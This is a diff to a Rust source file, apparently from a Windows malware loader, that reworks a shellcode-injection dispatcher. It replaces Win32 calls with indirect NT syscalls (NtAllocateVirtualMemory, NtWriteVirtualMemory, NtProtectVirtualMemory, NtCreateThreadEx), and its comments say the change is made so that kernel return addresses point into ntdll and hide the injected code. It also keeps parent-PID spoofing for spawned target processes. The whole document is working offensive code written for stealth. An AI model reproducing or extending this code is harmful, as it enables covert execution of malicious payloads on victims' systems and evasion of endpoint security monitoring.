@@ -1,16 +1,17 @@
 // injection.rs
-// Shellcode injection dispatcher.
+// Shellcode injection dispatcher using indirect NT syscalls.
 //
 // Consumes a TargetResult from target_select:
 //
-//   Existing(pid)  — opens the running process with inject rights and injects
-//                    directly, no process spawning.
+//   Existing(pid)  — opens the running process and injects directly.
+//   ToSpawn(path)  — spawns with PPID spoof, waits, then injects.
 //
-//   ToSpawn(path)  — spawns the process with a spoofed parent PID, waits for
-//                    its DLL chain to settle, then injects.
+// Both paths share the same NT syscall injection tail:
+//   NtAllocateVirtualMemory (RW) → NtWriteVirtualMemory →
+//   NtProtectVirtualMemory (RX) → NtCreateThreadEx
 //
-// Both paths share the same VirtualAllocEx → WriteProcessMemory →
-// VirtualProtect(RX) → CreateRemoteThread tail — never RWX.
+// Execution jumps to the `syscall` instruction inside ntdll, so the kernel
+// return address points into ntdll rather than our allocation.
 
 use std::ffi::c_void;
 use std::ptr::null_mut;
@@ -21,57 +22,77 @@ use windows::Win32::System::Threading::{
 };
 
 use crate::dynload;
+use crate::syscall::{
+    init_syscalls,
+    nt_alloc_virtual_memory,
+    nt_write_virtual_memory,
+    nt_protect_virtual_memory,
+    nt_create_thread_ex,
+};
 use crate::target_select::{find_inject_target, TargetResult};
 use crate::utils::to_wide_null;
 
 const PARENT_PROCESS_ATTR: usize = 0x00020000;
 const PROCESS_ALL_ACCESS:  u32   = 0x001FFFFF;
-const INJECT_ACCESS:       u32   = 0x0002 | 0x0008 | 0x0020; // CREATE_THREAD | VM_OPERATION | VM_WRITE
+const INJECT_ACCESS:       u32   = 0x0002 | 0x0008 | 0x0020;
 const PAGE_READWRITE:      u32   = 0x04;
 const PAGE_EXECUTE_READ:   u32   = 0x20;
 const MEM_COMMIT_RESERVE:  u32   = 0x3000;
+const THREAD_ALL_ACCESS:   u32   = 0x001FFFFF;
 
 pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
+    unsafe {
+        if !init_syscalls() {
+            return Err("syscall init failed".into());
+        }
+    }
     let target = find_inject_target().ok_or("no injectable target found")?;
     match target {
-        TargetResult::Existing(pid)    => inject_existing(pid, shellcode),
-        TargetResult::ToSpawn(path)    => inject_spawned(parent_pid, &path, shellcode),
+        TargetResult::Existing(pid) => inject_existing(pid, shellcode),
+        TargetResult::ToSpawn(path) => inject_spawned(parent_pid, &path, shellcode),
     }
 }
 
-// ── Shared injection tail ─────────────────────────────────────────────────────
+// ── Shared NT syscall injection tail ─────────────────────────────────────────
 
-unsafe fn do_inject(proc_handle: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
-    let fn_valloc_ex   = dynload::virtual_alloc_ex()    .ok_or("VirtualAllocEx")?;
-    let fn_vprotect_ex = dynload::virtual_protect_ex()  .ok_or("VirtualProtectEx")?;
-    let fn_write_mem   = dynload::write_process_memory() .ok_or("WriteProcessMemory")?;
-    let fn_crt         = dynload::create_remote_thread() .ok_or("CreateRemoteThread")?;
-    let fn_close       = dynload::close_handle()         .ok_or("CloseHandle")?;
+unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
+    let fn_close = dynload::close_handle().ok_or("CloseHandle")?;
 
-    let mem = fn_valloc_ex(
-        proc_handle, null_mut(),
-        shellcode.len(), MEM_COMMIT_RESERVE, PAGE_READWRITE,
+    // NtAllocateVirtualMemory RW
+    let mut base: *mut c_void = null_mut();
+    let mut region_size = shellcode.len();
+    let status = nt_alloc_virtual_memory(
+        proc, &mut base, 0, &mut region_size,
+        MEM_COMMIT_RESERVE, PAGE_READWRITE,
     );
-    if mem.is_null() {
-        return Err("VirtualAllocEx failed".into());
+    if status < 0 || base.is_null() {
+        return Err(format!("NtAllocateVirtualMemory: {:#x}", status as u32));
     }
 
-    if fn_write_mem(
-        proc_handle, mem,
-        shellcode.as_ptr() as *const c_void, shellcode.len(), null_mut(),
-    ) == 0 {
-        return Err("WriteProcessMemory failed".into());
+    // NtWriteVirtualMemory
+    let status = nt_write_virtual_memory(
+        proc, base,
+        shellcode.as_ptr() as *const c_void,
+        shellcode.len(), null_mut(),
+    );
+    if status < 0 {
+        return Err(format!("NtWriteVirtualMemory: {:#x}", status as u32));
     }
 
+    // NtProtectVirtualMemory RW → RX
+    let mut protect_base = base;
+    let mut protect_size = shellcode.len();
     let mut old: u32 = 0;
-    fn_vprotect_ex(proc_handle, mem, shellcode.len(), PAGE_EXECUTE_READ, &mut old);
+    nt_protect_virtual_memory(proc, &mut protect_base, &mut protect_size, PAGE_EXECUTE_READ, &mut old);
 
-    let h_thread = fn_crt(
-        proc_handle, null_mut(), 0,
-        Some(std::mem::transmute(mem)),
-        null_mut(), 0, null_mut(),
+    // NtCreateThreadEx
+    let mut h_thread: *mut c_void = null_mut();
+    let status = nt_create_thread_ex(
+        &mut h_thread, THREAD_ALL_ACCESS, null_mut(),
+        proc, base as *const c_void, null_mut(),
+        0, 0, 0, 0, null_mut(),
     );
-    if !h_thread.is_null() {
+    if status >= 0 && !h_thread.is_null() {
         let _ = fn_close(h_thread);
     }
 
@@ -108,16 +129,13 @@ fn inject_spawned(parent_pid: u32, target_path: &str, shellcode: &[u8]) -> Resul
         let fn_create_process = dynload::create_process_w()       .ok_or("CreateProcessW")?;
         let fn_sleep          = dynload::sleep()                  .ok_or("Sleep")?;
 
-        // ── Open spoofed parent ───────────────────────────────────────────────
         let parent_handle = fn_open_process(PROCESS_ALL_ACCESS, 0, parent_pid);
         if parent_handle.is_null() {
             return Err("OpenProcess (parent) failed".into());
         }
 
-        // ── Build PROC_THREAD_ATTRIBUTE_LIST ──────────────────────────────────
         let mut attr_size: usize = 0;
         fn_init_attr(null_mut(), 1, 0, &mut attr_size);
-
         let mut attr_buf = vec![0u8; attr_size];
         let attr_list    = attr_buf.as_mut_ptr() as *mut c_void;
 
@@ -137,7 +155,6 @@ fn inject_spawned(parent_pid: u32, target_path: &str, shellcode: &[u8]) -> Resul
             return Err("UpdateProcThreadAttribute failed".into());
         }
 
-        // ── Spawn target with spoofed parent ──────────────────────────────────
         let mut si_ex: STARTUPINFOEXW = std::mem::zeroed();
         si_ex.StartupInfo.cb  = std::mem::size_of::<STARTUPINFOEXW>() as u32;
         si_ex.lpAttributeList = LPPROC_THREAD_ATTRIBUTE_LIST(attr_list as *mut _);
@@ -158,7 +175,6 @@ fn inject_spawned(parent_pid: u32, target_path: &str, shellcode: &[u8]) -> Resul
             return Err("CreateProcessW failed".into());
         }
 
-        // Allow DLL chain to settle before injecting.
         fn_sleep(500);
 
         let result = do_inject(pi.hProcess.0 as *mut c_void, shellcode);
